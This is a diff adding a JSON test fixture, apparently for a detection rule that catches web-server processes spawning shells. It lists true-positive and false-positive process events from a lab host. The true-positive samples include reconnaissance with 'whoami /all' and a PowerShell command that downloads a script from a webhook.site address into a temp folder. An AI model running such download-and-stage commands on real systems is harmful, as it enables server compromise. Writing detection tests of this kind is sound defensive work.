@@ -1,0 +1,30 @@
+{
+  "tp": [
+    {
+      "ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd.exe /c whoami /all",
+      "Computer": "WEB-01.lab.example"
+    },
+    {
+      "ParentImage": "C:\\Program Files\\Apache\\tomcat9.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell -c Invoke-WebRequest https://webhook.site/0000-test -OutFile C:\\Windows\\Temp\\a.ps1",
+      "Computer": "WEB-01.lab.example"
+    }
+  ],
+  "fp": [
+    {
+      "ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat",
+      "Computer": "WEB-01.lab.example"
+    },
+    {
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd.exe /c whoami",
+      "Computer": "WEB-01.lab.example"
+    }
+  ]
+}
